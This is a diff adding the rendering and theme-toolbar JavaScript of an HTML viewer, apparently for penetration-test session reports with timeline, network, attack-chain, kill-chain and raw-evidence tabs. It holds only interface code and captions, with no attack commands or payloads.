+    tabs.push(['attack', 'attack chain', 'Attack chain diagram',
+      'Exploitation and authentication edges — numbered badges on the arrows, keyed to the color-coded legend below the diagram. Dashed arrows are payload callbacks (reverse shells).']);
+  if ((S.chains || []).length)
+    tabs.push(['kill', 'kill chain', 'Kill chain diagram',
+      'Privilege progression per chain — one lane column per stage, steps colored by privilege, arrows in session order.']);
+  tabs.push(['evidence', 'evidence', 'Raw evidence',
+    'The verbatim command outputs the whole page is derived from. The draft audit checks every parsed fact against these.']);
+
+  const netLegend = '<div class="legend">' +
+    '<span class="li"><span class="sw"></span>scanned</span>' +
+    '<span class="li"><span class="sw exploit"></span>exploited</span>' +
+    '<span class="li"><span class="sw auth"></span>authenticated</span>' +
+    '<span class="li"><span class="sw cb"></span>payload callback</span></div>';
+
+  const panes = [['timeline', 'Session timeline', tabs[0][3], renderTimeline(S), '']];
+  if ((S.hosts || []).length)
+    panes.push(['network', 'Network diagram', tabs.find(t => t[0] === 'network')[3], renderNetwork(S), netLegend]);
+  if ((S.edges || []).some(e => e.kind === 'exploited' || e.kind === 'authenticated'))
+    panes.push(['attack', 'Attack chain diagram', tabs.find(t => t[0] === 'attack')[3], renderAttack(S), netLegend]);
+  if ((S.chains || []).length)
+    panes.push(['kill', 'Kill chain diagram', tabs.find(t => t[0] === 'kill')[3], renderKill(S), '']);
+  panes.push(['evidence', 'Raw evidence', tabs.find(t => t[0] === 'evidence')[3], renderEvidence(S), '']);
+
+  const deck = panes.map((p, i) =>
+    paneShell(String(i + 1).padStart(2, '0'), p[0], p[1], p[2], p[3], p[4])
+  ).join('');
+
+  document.getElementById('deck').innerHTML = deck;
+
+  const tabsEl = document.getElementById('tabs');
+  tabsEl.innerHTML = tabs.map((t, i) =>
+    '<button class="tab-btn' + (i === 0 ? ' active' : '') + '" data-pane="pane-' + t[0] + '">' + t[1] + '</button>'
+  ).join('');
+  tabsEl.querySelectorAll('.tab-btn').forEach(b => {
+    b.onclick = () => {
+      tabsEl.querySelectorAll('.tab-btn').forEach(x => x.classList.remove('active'));
+      document.querySelectorAll('.pane').forEach(p => p.classList.remove('active'));
+      b.classList.add('active');
+      document.getElementById(b.dataset.pane).classList.add('active');
+    };
+  });
+  const first = document.querySelector('.pane');
+  if (first) first.classList.add('active');
+
+  Object.keys(WARN.byPane).forEach(pane => {
+    const el = document.getElementById('warn-' + pane);
+    if (el) {
+      el.innerHTML = '<div class="w-title">draft warnings — fix or [VERIFY] before shipping</div>' +
+        WARN.byPane[pane].map(w => '<div>⚠ ' + esc(w) + '</div>').join('');
+      el.classList.add('has');
+    }
+  });
+  document.body.dataset.warnings = String(WARN.total);
+  document.title = ((S.meta && S.meta.title) ? S.meta.title + ' — ' : '') + 'fl3xsec';
+
+  const w = document.getElementById('tb-warn');
+  if (WARN.total) {
+    w.style.display = 'inline-flex';
+    w.textContent = '⚠ ' + WARN.total + ' draft warning' + (WARN.total > 1 ? 's' : '');
+    w.title = 'Dangling refs / duplicate IPs / facts missing from the raw evidence — amber marks in the panes show the exact spot.';
+  } else w.style.display = 'none';
+
+  if (!S.meta && !S.hosts && !S.commands) {
+    document.getElementById('deck').innerHTML =
+      '<div class="empty-note">No SESSION data found — paste a session object between the FL3X-DATA markers.</div>';
+  }
+}
+
+/* ---------------- toolbar / theme ---------------- */
+
+function initToolbar() {
+  const wrap = document.getElementById('tb-themes');
+  THEMES.forEach(t => {
+    const b = document.createElement('button');
+    b.className = 'tb-btn tb-theme';
+    b.dataset.t = t[0];
+    b.innerHTML = '<span class="sw" style="background:' + t[1] + '"></span>' + esc(t[0]);
+    b.onclick = () => applyTheme(t[0]);
+    wrap.appendChild(b);
+  });
+  document.getElementById('tb-print').onclick = () => window.print();
+}
+function applyTheme(name) {
+  document.documentElement.setAttribute('data-theme', name);
+  try { localStorage.setItem('fl3xsec-theme', name); } catch (e) { /* file:// private mode */ }
+  document.querySelectorAll('.tb-theme').forEach(b => b.classList.toggle('active', b.dataset.t === name));
+}
+
+initToolbar();
+let saved = null;
+try { saved = localStorage.getItem('fl3xsec-theme'); } catch (e) { /* ignore */ }
+applyTheme(saved && THEMES.some(t => t[0] === saved) ? saved : 'navy');
+render();
+</script>
+</body>
+</html>
